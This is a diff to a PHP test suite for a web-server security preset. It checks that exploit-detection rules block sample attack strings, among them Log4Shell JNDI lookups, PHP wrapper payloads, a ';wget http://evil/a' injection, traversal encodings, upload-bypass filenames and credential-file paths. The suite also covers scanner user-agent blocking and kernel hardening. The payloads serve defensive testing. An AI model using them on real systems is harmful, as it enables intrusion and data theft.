@@ -225,6 +225,35 @@ if (class_exists('SecpresetAPI')) {
 		&& strpos($sql, '(or|and)') !== false);
 	preset_check('SQL 注入正则不含 XML 属性危险字符',
 		is_string($sql) && !preg_match('/[\'"<>&]|]]>/', $sql));
+	preset_check('SQL 注入正则扩展覆盖排序注入/版本探测/LOAD DATA/存储过程',
+		is_string($sql) && stripos($sql, 'order[[:space:]]+by') !== false
+		&& stripos($sql, '@@version') !== false
+		&& stripos($sql, 'dumpfile') !== false
+		&& stripos($sql, 'load[[:space:]]+data') !== false
+		&& stripos($sql, 'procedure[[:space:]]+analyse') !== false);
+	$exploit = $api->exploitPattern();
+	preset_check('漏洞利用载荷正则覆盖 JNDI/混淆/封装器/命令注入/LFI 且 XML 安全',
+		is_string($exploit)
+		&& strpos($exploit, 'jndi') !== false
+		&& strpos($exploit, 'lower:j') !== false
+		&& strpos($exploit, 'php://') !== false
+		&& strpos($exploit, 'etc/(?:passwd') !== false
+		&& strpos($exploit, 'wget') !== false
+		&& !preg_match('/[\'"<>&]|]]>/', $exploit));
+	$exploitRe = '~' . $exploit . '~i';
+	preset_check('漏洞利用正则命中 Log4Shell/JNDI 混淆与 PHP 封装器/命令注入',
+		strlen($exploitRe) > 2
+		&& preg_match($exploitRe, '${jndi:ldap://evil/a}') === 1
+		&& preg_match($exploitRe, '${${lower:j}ndi:rmi://evil/a}') === 1
+		&& preg_match($exploitRe, 'php://filter/convert.base64-encode/resource=index.php') === 1
+		&& preg_match($exploitRe, 'data://text/plain;base64,PD9waHA=') === 1
+		&& preg_match($exploitRe, ';wget http://evil/a') === 1
+		&& preg_match($exploitRe, '`id`') === 1
+		&& preg_match($exploitRe, '/etc/passwd') === 1);
+	preset_check('漏洞利用正则不误伤普通参数值',
+		preg_match($exploitRe, 'hello world') === 0
+		&& preg_match($exploitRe, 'color=blue') === 0
+		&& preg_match($exploitRe, 'order_id=12345') === 0);
 	preset_check('防 CC 挑战页包含引擎占位符与 HTTP 头',
 		strpos($api->challengeHtml(), 'HTTP/1.1 200 OK') === 0
 		&& strpos($api->challengeHtml(), 'cbk_defender_') !== false);
@@ -236,9 +265,9 @@ if (class_exists('SecpresetAPI')) {
 	$res = $api->applyToVhost('site1', 'strict');
 	preset_check('首次严格应用成功', is_array($res) && !empty($res['ok']));
 	preset_check('首次严格应用标记 changed', !empty($res['changed']));
-	preset_check('首次严格应用 16 项功能全部 applied',
-		isset($res['features']) && count($res['features']) === 16
-		&& count(array_keys($res['features'], 'applied', true)) === 16);
+	preset_check('首次严格应用 17 项功能全部 applied',
+		isset($res['features']) && count($res['features']) === 17
+		&& count(array_keys($res['features'], 'applied', true)) === 17);
 
 	$chains = array();
 	$mounts = array();
@@ -258,12 +287,13 @@ if (class_exists('SecpresetAPI')) {
 		}
 	}
 
-	preset_check('BEGIN 挂载了 anticc / anti_sql / anti_up_inject / sec_preset_deny / sec_preset_limit',
-		isset($mounts['!anticc'], $mounts['!anti_sql'], $mounts['!anti_up_inject'], $mounts['!sec_preset_deny'], $mounts['!sec_preset_limit'])
+	preset_check('BEGIN 挂载了 anticc / anti_sql / anti_up_inject / sec_preset_deny / sec_preset_exploit / sec_preset_limit',
+		isset($mounts['!anticc'], $mounts['!anti_sql'], $mounts['!anti_up_inject'], $mounts['!sec_preset_deny'], $mounts['!sec_preset_exploit'], $mounts['!sec_preset_limit'])
 		&& $mounts['!anticc']['action'] === 'table:!anticc'
 		&& $mounts['!anti_sql']['action'] === 'table:!anti_sql'
 		&& $mounts['!anti_up_inject']['action'] === 'table:!anti_up_inject'
 		&& $mounts['!sec_preset_deny']['action'] === 'table:!sec_preset_deny'
+		&& $mounts['!sec_preset_exploit']['action'] === 'table:!sec_preset_exploit'
 		&& $mounts['!sec_preset_limit']['action'] === 'table:!sec_preset_limit');
 
 	$cc = isset($chains['!anticc']) ? $chains['!anticc'] : null;
@@ -351,15 +381,23 @@ if (class_exists('SecpresetAPI')) {
 		&& substr($upFile, -1) === '$'
 		&& intval($upChain['models']['mark_post_file']['icase']) === 1);
 	$upPat = $upFile !== '' ? '~' . $upFile . '~i' : '';
-	preset_check('上传规则拦截尾点/空格与双扩展名脚本绕过',
+	preset_check('上传规则拦截尾点/空格/分号/ADS 与双扩展名脚本绕过',
 		$upPat !== ''
 		&& preg_match($upPat, 'shell.php') === 1
 		&& preg_match($upPat, 'shell.PHP.') === 1
 		&& preg_match($upPat, 'shell.php ') === 1
 		&& preg_match($upPat, 'shell.php.jpg') === 1
+		&& preg_match($upPat, 'shell.asp;.jpg') === 1
+		&& preg_match($upPat, 'shell.php::$DATA') === 1
 		&& preg_match($upPat, 'shell.phtml%00.jpg') === 1
 		&& preg_match($upPat, 'normal.jpg') === 0
 		&& preg_match($upPat, 'archive.zip') === 0);
+	preset_check('上传规则拒绝 .htaccess/.user.ini/web.config 等执行配置上传',
+		$upPat !== ''
+		&& preg_match($upPat, '.htaccess') === 1
+		&& preg_match($upPat, 'upload/.htaccess') === 1
+		&& preg_match($upPat, '.user.ini') === 1
+		&& preg_match($upPat, 'web.config') === 1);
 
 	preset_check('敏感路径链包含 VCS/.env/备份后缀并动作 deny',
 		isset($chains['secpreset_vcs_v1'], $chains['secpreset_env_v1'], $chains['secpreset_backup_v1'])
@@ -369,26 +407,100 @@ if (class_exists('SecpresetAPI')) {
 		&& strpos($chains['secpreset_env_v1']['models']['acl_reg_path']['path'], '.env') !== false
 		&& strpos($chains['secpreset_backup_v1']['models']['acl_reg_path']['path'], '(bak|') !== false);
 	$pathGuard = isset($chains['secpreset_path_guard_v1']) ? $chains['secpreset_path_guard_v1'] : null;
+	$pathGuardPath = is_array($pathGuard) && isset($pathGuard['models']['acl_reg_path']['path'])
+		? strval($pathGuard['models']['acl_reg_path']['path']) : '';
 	preset_check('路径穿越/编码绕过/空字节污染经 acl_reg_path 拒绝',
 		is_array($pathGuard) && $pathGuard['table'] === '!sec_preset_deny'
 		&& $pathGuard['arr']['action'] === 'deny'
 		&& isset($pathGuard['models']['acl_reg_path'])
-		&& strpos($pathGuard['models']['acl_reg_path']['path'], '(?:\\.|%2e){2}') !== false
-		&& strpos($pathGuard['models']['acl_reg_path']['path'], '%2e%2e') !== false
-		&& strpos($pathGuard['models']['acl_reg_path']['path'], '%252e') !== false
-		&& strpos($pathGuard['models']['acl_reg_path']['path'], '%2e%2f') !== false
-		&& strpos($pathGuard['models']['acl_reg_path']['path'], '%00') !== false
+		&& strpos($pathGuardPath, '(?:\\.|%2e){2}') !== false
+		&& strpos($pathGuardPath, '%2e%2e') !== false
+		&& strpos($pathGuardPath, '%252e') !== false
+		&& strpos($pathGuardPath, '%2e%2f') !== false
+		&& strpos($pathGuardPath, '%00') !== false
 		&& intval($pathGuard['models']['acl_reg_path']['nc']) === 1);
+	$pathGuardRe = $pathGuardPath !== '' ? '~' . $pathGuardPath . '~i' : '';
+	preset_check('路径污染规则拦截双编码分隔符/混合穿越/Overlong/Unicode 穿越',
+		$pathGuardRe !== ''
+		&& strpos($pathGuardPath, '%252f') !== false
+		&& strpos($pathGuardPath, '%255c') !== false
+		&& strpos($pathGuardPath, '%c0%ae') !== false
+		&& strpos($pathGuardPath, '%u002e') !== false
+		&& strpos($pathGuardPath, '%uff0e') !== false
+		&& preg_match($pathGuardRe, '/..%2fadmin') === 1
+		&& preg_match($pathGuardRe, '/%2e%2e%2fetc') === 1
+		&& preg_match($pathGuardRe, '/..%5cwindows') === 1
+		&& preg_match($pathGuardRe, '/%252e%252e%252f') === 1
+		&& preg_match($pathGuardRe, '/%c0%ae%c0%ae/') === 1
+		&& preg_match($pathGuardRe, '/%uff0e%uff0e/') === 1
+		&& preg_match($pathGuardRe, '/normal/path') === 0
+		&& preg_match($pathGuardRe, '/files/report.pdf') === 0);
 	$exposeGuard = isset($chains['secpreset_expose_guard_v1']) ? $chains['secpreset_expose_guard_v1'] : null;
+	$exposePath = is_array($exposeGuard) && isset($exposeGuard['models']['acl_reg_path']['path'])
+		? strval($exposeGuard['models']['acl_reg_path']['path']) : '';
 	preset_check('部署配置文件暴露（.htaccess/composer.json/Dockerfile 等）被拒绝',
 		is_array($exposeGuard) && $exposeGuard['table'] === '!sec_preset_deny'
 		&& $exposeGuard['arr']['action'] === 'deny'
 		&& isset($exposeGuard['models']['acl_reg_path'])
-		&& strpos($exposeGuard['models']['acl_reg_path']['path'], 'htaccess') !== false
-		&& strpos($exposeGuard['models']['acl_reg_path']['path'], 'composer') !== false
-		&& strpos($exposeGuard['models']['acl_reg_path']['path'], 'Dockerfile') !== false
-		&& strpos($exposeGuard['models']['acl_reg_path']['path'], 'docker-compose') !== false
+		&& strpos($exposePath, 'htaccess') !== false
+		&& strpos($exposePath, 'composer') !== false
+		&& strpos($exposePath, 'Dockerfile') !== false
+		&& strpos($exposePath, 'docker-compose') !== false
 		&& intval($exposeGuard['models']['acl_reg_path']['nc']) === 1);
+	$exposeRe = $exposePath !== '' ? '~' . $exposePath . '~i' : '';
+	preset_check('部署元数据扩展拦截 .idea/.vscode/id_rsa/.aws 凭据与 actuator/server-status',
+		$exposeRe !== ''
+		&& strpos($exposePath, 'actuator') !== false
+		&& strpos($exposePath, 'server-status') !== false
+		&& strpos($exposePath, 'id_rsa') !== false
+		&& strpos($exposePath, '\\.aws/credentials') !== false
+		&& preg_match($exposeRe, '/actuator/env') === 1
+		&& preg_match($exposeRe, '/actuator/heapdump') === 1
+		&& preg_match($exposeRe, '/server-status') === 1
+		&& preg_match($exposeRe, '/.idea/workspace.xml') === 1
+		&& preg_match($exposeRe, '/.vscode/settings.json') === 1
+		&& preg_match($exposeRe, '/.aws/credentials') === 1
+		&& preg_match($exposeRe, '/backup/id_rsa') === 1
+		&& preg_match($exposeRe, '/index.php') === 0);
+	$exploitParamChain = isset($chains['secpreset_exploit_param_v1']) ? $chains['secpreset_exploit_param_v1'] : null;
+	$exploitNameChain = isset($chains['secpreset_exploit_name_v1']) ? $chains['secpreset_exploit_name_v1'] : null;
+	$exploitPathChain = isset($chains['secpreset_exploit_path_v1']) ? $chains['secpreset_exploit_path_v1'] : null;
+	preset_check('漏洞利用载荷对 GET/POST 参数值/参数名/URL 路径扫描拒绝',
+		is_array($exploitParamChain) && $exploitParamChain['table'] === '!sec_preset_exploit'
+		&& $exploitParamChain['arr']['action'] === 'deny'
+		&& isset($exploitParamChain['models']['mark_param'])
+		&& $exploitParamChain['models']['mark_param']['value'] === $exploit
+		&& $exploitParamChain['models']['mark_param']['charset'] === 'utf-8'
+		&& intval($exploitParamChain['models']['mark_param']['get']) === 1
+		&& intval($exploitParamChain['models']['mark_param']['post']) === 1
+		&& is_array($exploitNameChain) && $exploitNameChain['table'] === '!sec_preset_exploit'
+		&& isset($exploitNameChain['models']['acl_reg_param'])
+		&& $exploitNameChain['models']['acl_reg_param']['param'] === $exploit
+		&& intval($exploitNameChain['models']['acl_reg_param']['nc']) === 1
+		&& is_array($exploitPathChain) && $exploitPathChain['table'] === '!sec_preset_exploit'
+		&& isset($exploitPathChain['models']['acl_reg_path'])
+		&& $exploitPathChain['models']['acl_reg_path']['path'] === $exploit
+		&& intval($exploitPathChain['models']['acl_reg_path']['nc']) === 1);
+	$exploitHeaderRules = array(
+		'secpreset_exploit_cookie_v1' => 'Cookie',
+		'secpreset_exploit_referer_v1' => 'Referer',
+		'secpreset_exploit_ua_v1' => 'User-Agent',
+		'secpreset_exploit_xff_v1' => 'X-Forwarded-For',
+	);
+	$exploitHeaderOk = true;
+	foreach ($exploitHeaderRules as $chainName => $headerName) {
+		if (!isset($chains[$chainName])
+			|| $chains[$chainName]['table'] !== '!sec_preset_exploit'
+			|| $chains[$chainName]['arr']['action'] !== 'deny'
+			|| !isset($chains[$chainName]['models']['acl_header'])
+			|| $chains[$chainName]['models']['acl_header']['header'] !== $headerName
+			|| intval($chains[$chainName]['models']['acl_header']['regex']) !== 1
+			|| intval($chains[$chainName]['models']['acl_header']['nc']) !== 1
+			|| $chains[$chainName]['models']['acl_header']['val'] !== $exploit) {
+			$exploitHeaderOk = false;
+		}
+	}
+	preset_check('漏洞利用载荷对 Cookie/Referer/User-Agent/X-Forwarded-For 头扫描拒绝', $exploitHeaderOk);
 	/* 新增：连接层 DDoS 频率上限（非静态请求） */
 	$rateChain = isset($chains['secpreset_ip_rate_v1']) ? $chains['secpreset_ip_rate_v1'] : null;
 	preset_check('DDoS 频率上限链写入 acl_ip_rate 严格 600/10 秒并排除静态资源',
@@ -414,7 +526,10 @@ if (class_exists('SecpresetAPI')) {
 		&& intval($scanChain['models']['acl_header']['regex']) === 1
 		&& intval($scanChain['models']['acl_header']['nc']) === 1
 		&& strpos($scanChain['models']['acl_header']['val'], 'sqlmap') !== false
-		&& strpos($scanChain['models']['acl_header']['val'], 'nikto') !== false);
+		&& strpos($scanChain['models']['acl_header']['val'], 'nikto') !== false
+		&& strpos($scanChain['models']['acl_header']['val'], 'nuclei') !== false
+		&& strpos($scanChain['models']['acl_header']['val'], 'feroxbuster') !== false
+		&& strpos($scanChain['models']['acl_header']['val'], 'dalfox') !== false);
 
 	/* 新增：HTTP 参数污染（HPP）/参数炸弹上限 */
 	$paramCountChain = isset($chains['secpreset_param_count_v1']) ? $chains['secpreset_param_count_v1'] : null;
@@ -546,10 +661,16 @@ if (class_exists('SecpresetAPI')) {
 		&& $hardChain['models']['mark_add_header#nosniff']['val'] === 'nosniff'
 		&& $hardChain['models']['mark_add_header#referrer']['attr'] === 'Referrer-Policy'
 		&& strpos($hardChain['models']['mark_add_header#referrer']['val'], 'strict-origin-when-cross-origin') !== false);
+	preset_check('响应链补充 X-Frame-Options: SAMEORIGIN 防点击劫持',
+		is_array($hardChain)
+		&& isset($hardChain['models']['mark_add_header#frame'])
+		&& $hardChain['models']['mark_add_header#frame']['attr'] === 'X-Frame-Options'
+		&& $hardChain['models']['mark_add_header#frame']['val'] === 'SAMEORIGIN'
+		&& intval($hardChain['models']['mark_add_header#frame']['force']) === 0);
 	preset_check('未启用 SSL 端口时不写入 HTTP→HTTPS 强制跳转链',
 		!isset($GLOBALS['pf_state']['site1']['chains']['BEGIN']['secpreset_https_redirect_v1']));
 	preset_check('首次应用写入预设版本标记用于后续升级迁移',
-		isset($GLOBALS['pf_state']['site1']['chains']['!sec_preset_meta']['secpreset_version_v3']));
+		isset($GLOBALS['pf_state']['site1']['chains']['!sec_preset_meta']['secpreset_version_v4']));
 
 	$syncCalls = 0;
 	foreach ($GLOBALS['pf_apicalls'] as $a) {
@@ -564,8 +685,8 @@ if (class_exists('SecpresetAPI')) {
 	$GLOBALS['pf_apicalls'] = array();
 	$res2 = $api->applyToVhost('site1', 'strict');
 	preset_check('重复应用成功且 changed=false', is_array($res2) && !empty($res2['ok']) && empty($res2['changed']));
-	preset_check('重复应用 16 项全部 skipped',
-		isset($res2['features']) && count(array_keys($res2['features'], 'skipped', true)) === 16);
+	preset_check('重复应用 17 项全部 skipped',
+		isset($res2['features']) && count(array_keys($res2['features'], 'skipped', true)) === 17);
 	$newAdds = 0;
 	for ($i = $callsBefore; $i < count($GLOBALS['pf_calls']); ++$i) {
 		if ($GLOBALS['pf_calls'][$i]['method'] === 'addChain') {
@@ -580,10 +701,10 @@ if (class_exists('SecpresetAPI')) {
 	$GLOBALS['pf_calls'] = array();
 	$GLOBALS['pf_apicalls'] = array();
 	$mb = $api->applyToVhost('sitemode', 'balanced');
-	preset_check('均衡档首次应用 15 项 applied',
+	preset_check('均衡档首次应用 16 项 applied',
 		is_array($mb) && !empty($mb['ok']) && !empty($mb['changed'])
-		&& count($mb['features']) === 15
-		&& count(array_keys($mb['features'], 'applied', true)) === 15);
+		&& count($mb['features']) === 16
+		&& count(array_keys($mb['features'], 'applied', true)) === 16);
 	$state = $GLOBALS['pf_state']['sitemode']['chains'];
 	preset_check('均衡档防 CC/IP 频控/参数上限使用均衡阈值且不写备份后缀链',
 		intval($state['!anticc']['!anticc']['models']['mark_anti_cc']['request']) === 50
@@ -599,14 +720,15 @@ if (class_exists('SecpresetAPI')) {
 	$state = $GLOBALS['pf_state']['sitemode']['chains'];
 	preset_check('均衡→严格升级成功且 changed=true',
 		is_array($ms) && !empty($ms['ok']) && !empty($ms['changed']));
-	preset_check('均衡→严格升级 5 项更新/新增 + 11 项 skipped',
+	preset_check('均衡→严格升级 5 项更新/新增 + 12 项 skipped',
 		isset($ms['features']['anticc'], $ms['features']['upload'], $ms['features']['ip_rate'], $ms['features']['backup'], $ms['features']['param_guard'])
 		&& $ms['features']['anticc'] === 'applied'
 		&& $ms['features']['upload'] === 'applied'
 		&& $ms['features']['ip_rate'] === 'applied'
 		&& $ms['features']['backup'] === 'applied'
 		&& $ms['features']['param_guard'] === 'applied'
-		&& count(array_keys($ms['features'], 'skipped', true)) === 11);
+		&& $ms['features']['exploit_guard'] === 'skipped'
+		&& count(array_keys($ms['features'], 'skipped', true)) === 12);
 	$strictUpload = isset($state['!anti_up_inject']['secpreset_upload_v1'])
 		? $state['!anti_up_inject']['secpreset_upload_v1']['models']['mark_post_file']['filename'] : '';
 	preset_check('严格档阈值/上传后缀/备份链/参数上限实际更新到访问控制链',
@@ -639,9 +761,9 @@ if (class_exists('SecpresetAPI')) {
 			++$writes;
 		}
 	}
-	preset_check('升级后重复严格应用零写入/零同步且 16 项 skipped',
+	preset_check('升级后重复严格应用零写入/零同步且 17 项 skipped',
 		is_array($ms2) && !empty($ms2['ok']) && empty($ms2['changed'])
-		&& count(array_keys($ms2['features'], 'skipped', true)) === 16
+		&& count(array_keys($ms2['features'], 'skipped', true)) === 17
 		&& $writes === 0 && count($GLOBALS['pf_apicalls']) === 0);
 
 	/* 严格→均衡降级：阈值回落、备份后缀链清理、标记切换 */
@@ -653,7 +775,7 @@ if (class_exists('SecpresetAPI')) {
 		? $state['!anti_up_inject']['secpreset_upload_v1']['models']['mark_post_file']['filename'] : '';
 	preset_check('严格→均衡降级更新阈值与上传后缀并清理备份后缀链',
 		is_array($md) && !empty($md['ok']) && !empty($md['changed'])
-		&& count($md['features']) === 15
+		&& count($md['features']) === 16
 		&& intval($state['!anticc']['!anticc']['models']['mark_anti_cc']['request']) === 50
 		&& intval($state['!anticc']['secpreset_cc_pathinfo_v1']['models']['mark_anti_cc']['request']) === 50
 		&& intval($state['!sec_preset_limit']['secpreset_ip_rate_v1']['models']['acl_ip_rate']['request']) === 1200
@@ -770,12 +892,12 @@ if (class_exists('SecpresetAPI')) {
 	preset_check('applyAll 忽略 CDN/空名并去重，2 个站点全部成功',
 		is_array($all) && !empty($all['success']) && intval($all['total']) === 2
 		&& intval($all['sites_ok']) === 2 && intval($all['sites_failed']) === 0);
-	preset_check('applyAll 汇总 32 项新应用',
-		intval($all['features_applied']) === 32 && intval($all['features_skipped']) === 0);
+	preset_check('applyAll 汇总 34 项新应用',
+		intval($all['features_applied']) === 34 && intval($all['features_skipped']) === 0);
 	$all2 = $api->applyAll('strict');
-	preset_check('applyAll 再次执行幂等 32 项 skipped',
+	preset_check('applyAll 再次执行幂等 34 项 skipped',
 		is_array($all2) && !empty($all2['success'])
-		&& intval($all2['features_applied']) === 0 && intval($all2['features_skipped']) === 32);
+		&& intval($all2['features_applied']) === 0 && intval($all2['features_skipped']) === 34);
 
 	$GLOBALS['pf_vhosts'] = false;
 	$allBad = $api->applyAll('strict');
@@ -824,7 +946,7 @@ if (class_exists('SecpresetAPI')) {
 	$GLOBALS['pf_apicalls'] = array();
 	$GLOBALS['pf_port'] = '';
 	$up1 = $api->applyToVhost('siteup', 'strict');
-	unset($GLOBALS['pf_state']['siteup']['chains']['!sec_preset_meta']['secpreset_version_v3']);
+	unset($GLOBALS['pf_state']['siteup']['chains']['!sec_preset_meta']['secpreset_version_v4']);
 	$GLOBALS['pf_state']['siteup|response']['chains']['BEGIN']['secpreset_resp_hardening_v1']['models'] = array(
 		'mark_remove_header#server' => array('attr' => 'Server', 'val' => '.*'),
 	);
@@ -855,7 +977,7 @@ if (class_exists('SecpresetAPI')) {
 		&& in_array('!sec_preset_deny:secpreset_path_guard_v1', $upEdits, true)
 		&& isset($upHard['mark_remove_header#aspnet'], $upHard['mark_remove_header#generator'])
 		&& strpos($upPath, '%2e%2e') !== false
-		&& isset($GLOBALS['pf_state']['siteup']['chains']['!sec_preset_meta']['secpreset_version_v3'])
+		&& isset($GLOBALS['pf_state']['siteup']['chains']['!sec_preset_meta']['secpreset_version_v4'])
 		&& $upSync === 1);
 	$GLOBALS['pf_calls'] = array();
 	$GLOBALS['pf_apicalls'] = array();
@@ -866,9 +988,9 @@ if (class_exists('SecpresetAPI')) {
 			++$upWrites;
 		}
 	}
-	preset_check('版本刷新后再次应用恢复幂等零写入/零同步且 16 项 skipped',
+	preset_check('版本刷新后再次应用恢复幂等零写入/零同步且 17 项 skipped',
 		is_array($up3) && !empty($up3['ok']) && empty($up3['changed'])
-		&& count(array_keys($up3['features'], 'skipped', true)) === 16
+		&& count(array_keys($up3['features'], 'skipped', true)) === 17
 		&& $upWrites === 0 && count($GLOBALS['pf_apicalls']) === 0);
 }
 
@@ -898,6 +1020,11 @@ preset_check('安全页文案说明防屏蔽/抗劫持与路径穿越污染防�
 	&& strpos($tpl, 'HSTS') !== false
 	&& strpos($tpl, '路径穿越') !== false
 	&& strpos($tpl, 'Server') !== false);
+preset_check('安全页文案说明漏洞利用载荷扫描与点击劫持防护',
+	strpos($tpl, 'JNDI') !== false
+	&& strpos($tpl, 'php://') !== false
+	&& strpos($tpl, 'X-Frame-Options') !== false
+	&& strpos($tpl, 'actuator') !== false);
 $vhostApi = (string) @file_get_contents($web . '/framework/api/vhost.api.php');
 preset_check('建站成功后按预设自动套用（失败不阻断建站）',
 	strpos($vhostApi, "'secpreset', 'applyForNewVhost'") !== false
@@ -917,6 +1044,10 @@ preset_check('宿主严格基线包含 ARP 欺骗/代理 ARP 抗污染加固',
 preset_check('宿主严格基线包含共享目录 FIFO/普通文件篡改防护',
 	strpos($libSecurity, 'fs.protected_fifos = 2') !== false
 	&& strpos($libSecurity, 'fs.protected_regular = 2') !== false);
+preset_check('宿主严格基线限制 ptrace/perf/空指针映射降低提权与内存窃取面',
+	strpos($libSecurity, 'kernel.yama.ptrace_scope = 1') !== false
+	&& strpos($libSecurity, 'kernel.perf_event_paranoid = 3') !== false
+	&& strpos($libSecurity, 'vm.mmap_min_addr = 65536') !== false);
 $mk = (string) @file_get_contents($root . '/Makefile');
 preset_check('Makefile 提供 security-preset 一键入口',
 	strpos($mk, 'security-preset:') !== false);
